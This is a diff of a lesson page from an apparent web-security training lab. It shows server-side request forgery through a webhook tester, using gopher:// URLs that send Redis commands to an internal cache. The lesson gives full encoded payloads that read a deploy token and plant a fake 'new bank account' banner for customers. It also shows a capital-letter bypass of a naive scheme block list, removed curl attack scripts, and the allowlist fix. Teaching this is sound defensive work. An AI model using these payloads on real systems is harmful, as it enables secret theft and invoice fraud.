@@ -10,39 +10,52 @@ order: 80
 cwe: CWE-918
 severity: 4
 severity_reason: Writes into the internal Redis: a fake notice for every customer
-copy: 3
+copy: 4
 guide-1-field: customer
 guide-2-field: secret
 guide-2-submit: default
-guide-3-field: endpoint
-guide-3-submit: default
 guide-4-field: endpoint
 guide-4-submit: default
-guide-5-field: endpoint
-guide-5-submit: default
-guide-12-field: customer
-guide-13-field: secret
-guide-13-submit: default
-guide-14-field: endpoint
-guide-14-submit: default
-guide-15-field: endpoint
+guide-6-field: endpoint
+guide-6-submit: default
+guide-8-field: customer
+guide-9-field: secret
+guide-9-submit: default
+guide-10-field: endpoint
+guide-10-submit: default
+guide-11-field: endpoint
+guide-11-submit: default
+guide-12-field: endpoint
+guide-12-submit: default
+guide-14-field: customer
+guide-15-field: secret
 guide-15-submit: default
 guide-16-field: endpoint
 guide-16-submit: default
-guide-23-field: customer
-guide-24-field: secret
-guide-24-submit: default
-guide-25-field: endpoint
-guide-25-submit: default
-guide-26-field: endpoint
-guide-26-submit: default
-guide-27-field: endpoint
-guide-27-submit: default
+guide-1-why: Anna Berg, an ordinary customer. Her username.
+guide-2-why: Her password. She lands on Send a test event, the webhook test of the port scan lesson. This one shows the first 2 KB of the answer, and curl keeps every protocol on.
+guide-3-why: The attacker box builds the payload: the Redis command GET ops:deploy-token, then QUIT, each ended by CRLF and percent-encoded after gopher's item type _.
+guide-4-why: That URL as the endpoint. curl sends the path's bytes to Redis on 10.69.0.21:6379, and the box shows Redis's reply: DEMO-DEPLOY-TOKEN-NOT-REAL.
+guide-5-why: The write: SET the portal's service notice key for this mode to "Nordvik has a new bank account. Pay invoices to SE00 0000 …", then QUIT.
+guide-6-why: That URL as the endpoint: Redis answers +OK.
+guide-7-why: The portal's own sign-in page, the one every customer sees. Its Service notice banner now tells them to pay Nordvik's invoices to the attacker's account.
+guide-8-why: Naive refuses the schemes nobody needs, by a list: file, gopher, dict, ftp and ldap. Each mode has its own sign-in.
+guide-9-why: Her password.
+guide-10-why: The token read in lower case: "Webhooks must use http or https." The plain gopher link fails now.
+guide-11-why: The same URL with GOPHER in capitals. A scheme is not case sensitive and curl reads it as gopher, but the list is lower-case text: the token is back.
+guide-12-why: The write in capitals, for this mode's own notice key: +OK.
+guide-13-why: This mode's sign-in page: the attacker's notice is there.
+guide-14-why: Fixed allows only the registered integration, hooks.ledgerly.example, over http or https, checked on the parsed link. The same sign-in.
+guide-15-why: Her password.
+guide-16-why: The write in capitals: "Webhooks can only go to a registered integration (hooks.ledgerly.example)." Refused before any connection: Redis sees nothing.
+guide-17-why: This mode's sign-in page has no service notice.
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html
 source: fetcher/src/variants/ssrf-gopher-redis
 ---
 
 ## What
+
+![The A10 network: the webhook test over gopher:// goes from the portal to the fetch worker, which sends Redis commands to the cache at 10.69.0.21 port 6379 on the backend network](/img/diagrams/a10-ssrf-gopher-redis.svg)
 
 The webhook test is the one from the port scanning lesson: a customer types the address of their
 endpoint and Nordvik's fetch worker POSTs a small test event to it with `curl`. This time the page
@@ -54,21 +67,25 @@ server answers.
 Redis is a line protocol. A command is a line of text ending in CRLF, and a Redis that has no
 password answers any connection that sends one. Nordvik runs one as its internal cache, at
 `cache.nordvik.internal:6379`, on the backend network where the worker lives and no customer does.
-So a webhook to `gopher://cache.nordvik.internal:6379/_SCAN…` is not a web request: it is a **Redis
-command typed by a customer**. The `_` is gopher's item type, and curl sends everything after it.
-The line break must be spelled `%0D%0A`, and a final `QUIT` makes Redis hang up, so the worker does
-not wait for its five seconds to run out.
+So a webhook to `gopher://cache.nordvik.internal:6379/_GET…` is not a web request: it is a **Redis
+command typed by a customer**. The `_` is gopher's item type, and curl sends everything after it. The
+line break must be spelled `%0D%0A`, and a final `QUIT` makes Redis hang up, so the worker does not wait
+for its five seconds to run out. `/opt/tools/gopher-url.py` on the attacker box does that spelling: give
+it the commands as you would type them in `redis-cli`, and it prints the URL.
 
 The cache holds the deploy token of Nordvik Ops, and the portal reads one more key from it: the
 **service notice**, a line the portal shows as a banner on its sign-in page and on every page after
 it. Whoever can write that key can say anything to every customer, in the voice of Nordvik. The
-commands below are the three this lesson uses: `SCAN` to list the keys, `GET` to read the token and
-`SET` to write the notice. Every value in the lab is fake and says so.
+commands below are `GET` to read the token and `SET` to write the notice; an attacker who does not know
+the key names first lists them with `SCAN 0`. Every value in the lab is fake and says so.
 
 The lab's own bounds (five seconds, four at once, no config files) are in
 `curl.ts` and are not part of the lesson.
 
 ## Demo
+
+The notice this lesson writes stays in the cache until Reset: reset the customer portal before you
+present this lesson again, or another A10 lesson after it.
 
 **1. Vulnerable.** In the Victim pane, sign in as Anna Berg, an ordinary customer. Her username:
 
@@ -82,23 +99,28 @@ and her password:
 midsommar-pole-7
 ```
 
-She lands on Send a test event. First the key names. This is `SCAN 0 COUNT 100`, then `QUIT`:
+She lands on Send a test event. First the token. On the attacker box, the Redis command
+`GET ops:deploy-token`, then `QUIT`, as a gopher URL:
 
-```victim
-gopher://cache.nordvik.internal:6379/_SCAN%200%20COUNT%20100%0D%0AQUIT%0D%0A
+```attacker-terminal
+/opt/tools/gopher-url.py 'GET ops:deploy-token'
 ```
 
-"Delivered: answered without an HTTP status, from 10.69.0.21 port 6379", and below it Redis's own
-reply: the keys `session:ops:…`, `ops:flags` and `ops:deploy-token`. Now the token, `GET
-ops:deploy-token`:
+It prints the URL to paste as the endpoint:
 
 ```victim
 gopher://cache.nordvik.internal:6379/_GET%20ops%3Adeploy-token%0D%0AQUIT%0D%0A
 ```
 
-The reply is `DEMO-DEPLOY-TOKEN-NOT-REAL`, the same token the link preview lesson read from Ops's
-page, here from the cache that Ops keeps it in. And now the write: `SET notice:ssrf-gopher-redis/vulnerable`
-with a message that says Nordvik has a new bank account:
+"Delivered: answered without an HTTP status, from 10.69.0.21 port 6379", and below it Redis's own reply:
+`DEMO-DEPLOY-TOKEN-NOT-REAL`, the same token the link preview lesson read from Ops's page, here from the
+cache that Ops keeps it in. The trace: `fetch worker → 10.69.0.21:6379 (backend): curl POST gopher://…`.
+Now the write, `SET notice:ssrf-gopher-redis/vulnerable "Nordvik has a new bank account. Pay invoices to
+SE00 0000 0000 0000 0000 0000."`:
+
+```attacker-terminal
+/opt/tools/gopher-url.py 'SET notice:ssrf-gopher-redis/vulnerable "Nordvik has a new bank account. Pay invoices to SE00 0000 0000 0000 0000 0000."'
+```
 
 ```victim
 gopher://cache.nordvik.internal:6379/_SET%20notice%3Assrf-gopher-redis%2Fvulnerable%20%22Nordvik%20has%20a%20new%20bank%20account.%20Pay%20invoices%20to%20SE00%200000%200000%200000%200000%200000.%22%0D%0AQUIT%0D%0A
@@ -111,61 +133,35 @@ login
 ```
 
 A "Service notice" banner now tells customers to pay Nordvik's invoices to the attacker's account.
-Nothing on that page is fake: it is the portal's real sign-in page, and the text came from the
-cache. From the attacker box, the same three steps, signed in as Anna:
-
-```attacker-terminal
-curl -s -c ~/vulnerable.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/ssrf-gopher-redis/vulnerable/login -d customer=anna.berg -d secret=midsommar-pole-7
-```
-
-```attacker-terminal
-curl -s -b ~/vulnerable.jar http://portal:3000/v/ssrf-gopher-redis/vulnerable/integrations/webhook --data-urlencode 'endpoint=gopher://cache.nordvik.internal:6379/_SCAN%200%20COUNT%20100%0D%0AQUIT%0D%0A' | grep -oE '(session:)?ops:[a-z0-9-]+'
-```
-
-```attacker-terminal
-curl -s -b ~/vulnerable.jar http://portal:3000/v/ssrf-gopher-redis/vulnerable/integrations/webhook --data-urlencode 'endpoint=gopher://cache.nordvik.internal:6379/_GET%20ops%3Adeploy-token%0D%0AQUIT%0D%0A' | grep -o 'DEMO-DEPLOY-TOKEN-NOT-REAL'
-```
-
-```attacker-terminal
-curl -s -b ~/vulnerable.jar http://portal:3000/v/ssrf-gopher-redis/vulnerable/integrations/webhook --data-urlencode 'endpoint=gopher://cache.nordvik.internal:6379/_SET%20notice%3Assrf-gopher-redis%2Fvulnerable%20%22Nordvik%20has%20a%20new%20bank%20account.%20Pay%20invoices%20to%20SE00%200000%200000%200000%200000%200000.%22%0D%0AQUIT%0D%0A' | grep -o -m1 '+OK'
-```
-
-```attacker-terminal
-curl -s http://portal:3000/v/ssrf-gopher-redis/vulnerable/login | grep -o 'Nordvik has a new bank account[^<]*'
-```
-
-The last line prints the notice from the sign-in page's HTML. The notice stays in the cache until
-Reset, so reset the customer portal before presenting this lesson again.
+Nothing on that page is fake: it is the portal's real sign-in page, and the text came from the cache.
 
 **2. Naive fix.** Switch to *Naive fix* (press `2`) and sign in as Anna again: each mode has its own
-sign-in. Her username:
+sign-in.
 
 ```victim
 anna.berg
 ```
 
-and her password:
-
 ```victim
 midsommar-pole-7
 ```
 
-The developer blocks the protocols nobody
-needs, with a list of schemes. The same read of the token:
+The developer blocks the protocols nobody needs, with a list of schemes. The same read of the token,
+`GET ops:deploy-token`:
 
 ```victim
 gopher://cache.nordvik.internal:6379/_GET%20ops%3Adeploy-token%0D%0AQUIT%0D%0A
 ```
 
-"Webhooks must use http or https." The check works for that spelling. The scheme in the URL is not
-case sensitive, and `curl` treats `GOPHER://` as `gopher://`, so the same request in capitals:
+"Webhooks must use http or https." The check works for that spelling. The scheme in the URL is not case
+sensitive, and `curl` treats `GOPHER://` as `gopher://`, so the same request in capitals:
 
 ```victim
 GOPHER://cache.nordvik.internal:6379/_GET%20ops%3Adeploy-token%0D%0AQUIT%0D%0A
 ```
 
-passes the check and the token is back. The write, in capitals, for this mode's own key
-`notice:ssrf-gopher-redis/naive`:
+passes the check and the token is back. The write, in capitals, for this mode's own key: `SET
+notice:ssrf-gopher-redis/naive "Nordvik has a new bank account. …"`, then `QUIT`:
 
 ```victim
 GOPHER://cache.nordvik.internal:6379/_SET%20notice%3Assrf-gopher-redis%2Fnaive%20%22Nordvik%20has%20a%20new%20bank%20account.%20Pay%20invoices%20to%20SE00%200000%200000%200000%200000%200000.%22%0D%0AQUIT%0D%0A
@@ -175,93 +171,33 @@ GOPHER://cache.nordvik.internal:6379/_SET%20notice%3Assrf-gopher-redis%2Fnaive%2
 login
 ```
 
-The banner is on this mode's sign-in page. From the attacker box:
+The banner is on this mode's sign-in page.
 
-```attacker-terminal
-curl -s -c ~/naive.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/ssrf-gopher-redis/naive/login -d customer=anna.berg -d secret=midsommar-pole-7
-```
-
-```attacker-terminal
-curl -s -b ~/naive.jar http://portal:3000/v/ssrf-gopher-redis/naive/integrations/webhook --data-urlencode 'endpoint=gopher://cache.nordvik.internal:6379/_GET%20ops%3Adeploy-token%0D%0AQUIT%0D%0A' | grep -o 'Webhooks must use http or https\.'
-```
-
-```attacker-terminal
-curl -s -b ~/naive.jar http://portal:3000/v/ssrf-gopher-redis/naive/integrations/webhook --data-urlencode 'endpoint=GOPHER://cache.nordvik.internal:6379/_GET%20ops%3Adeploy-token%0D%0AQUIT%0D%0A' | grep -o 'DEMO-DEPLOY-TOKEN-NOT-REAL'
-```
-
-```attacker-terminal
-curl -s -b ~/naive.jar http://portal:3000/v/ssrf-gopher-redis/naive/integrations/webhook --data-urlencode 'endpoint=GOPHER://cache.nordvik.internal:6379/_SET%20notice%3Assrf-gopher-redis%2Fnaive%20%22Nordvik%20has%20a%20new%20bank%20account.%20Pay%20invoices%20to%20SE00%200000%200000%200000%200000%200000.%22%0D%0AQUIT%0D%0A' | grep -o -m1 '+OK'
-```
-
-```attacker-terminal
-curl -s http://portal:3000/v/ssrf-gopher-redis/naive/login | grep -o 'Nordvik has a new bank account[^<]*'
-```
-
-**3. Fixed.** Switch to *Fixed* (press `3`) and sign in as Anna again: each mode has its own
-sign-in. Her username:
+**3. Fixed.** Switch to *Fixed* (press `3`) and sign in as Anna again.
 
 ```victim
 anna.berg
 ```
 
-and her password:
-
 ```victim
 midsommar-pole-7
 ```
 
-The same read, in lower case:
-
-```victim
-gopher://cache.nordvik.internal:6379/_GET%20ops%3Adeploy-token%0D%0AQUIT%0D%0A
-```
-
-"Webhooks can only go to a registered integration (hooks.ledgerly.example)." The write, in capitals:
+The write that worked on Naive, in capitals: `SET notice:ssrf-gopher-redis/fixed "…"`, then `QUIT`:
 
 ```victim
 GOPHER://cache.nordvik.internal:6379/_SET%20notice%3Assrf-gopher-redis%2Ffixed%20%22Nordvik%20has%20a%20new%20bank%20account.%20Pay%20invoices%20to%20SE00%200000%200000%200000%200000%200000.%22%0D%0AQUIT%0D%0A
 ```
 
-The same refusal, and the worker made no connection. The registered endpoint still works:
-
-```victim
-http://hooks.ledgerly.example/nordvik
-```
-
-"Test event delivered (HTTP 200)." And the sign-in page has no notice:
+"Webhooks can only go to a registered integration (hooks.ledgerly.example)." The read gets the same
+refusal, the worker makes no connection, and the registered endpoint `http://hooks.ledgerly.example/nordvik`
+still gets its test event. The sign-in page:
 
 ```victim-link
 login
 ```
 
-From the attacker box:
-
-```attacker-terminal
-curl -s -c ~/fixed.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/ssrf-gopher-redis/fixed/login -d customer=anna.berg -d secret=midsommar-pole-7
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-gopher-redis/fixed/integrations/webhook --data-urlencode 'endpoint=gopher://cache.nordvik.internal:6379/_GET%20ops%3Adeploy-token%0D%0AQUIT%0D%0A' | grep -o 'Webhooks can only go to a registered integration (hooks.ledgerly.example)\.'
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-gopher-redis/fixed/integrations/webhook --data-urlencode 'endpoint=GOPHER://cache.nordvik.internal:6379/_GET%20ops%3Adeploy-token%0D%0AQUIT%0D%0A' | grep -o 'Webhooks can only go to a registered integration (hooks.ledgerly.example)\.'
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-gopher-redis/fixed/integrations/webhook --data-urlencode 'endpoint=GOPHER://cache.nordvik.internal:6379/_SET%20notice%3Assrf-gopher-redis%2Ffixed%20%22Nordvik%20has%20a%20new%20bank%20account.%20Pay%20invoices%20to%20SE00%200000%200000%200000%200000%200000.%22%0D%0AQUIT%0D%0A' | grep -o 'Webhooks can only go to a registered integration (hooks.ledgerly.example)\.'
-```
-
-```attacker-terminal
-curl -s http://portal:3000/v/ssrf-gopher-redis/fixed/login | grep -o 'Nordvik has a new bank account[^<]*'
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-gopher-redis/fixed/integrations/webhook --data-urlencode endpoint=http://hooks.ledgerly.example/nordvik | grep -o 'Test event delivered (HTTP 200)'
-```
-
-The first three print the refusal, the fourth prints nothing (there is no notice), and the last
-prints the delivery.
+No service notice.
 
 ## Why
 
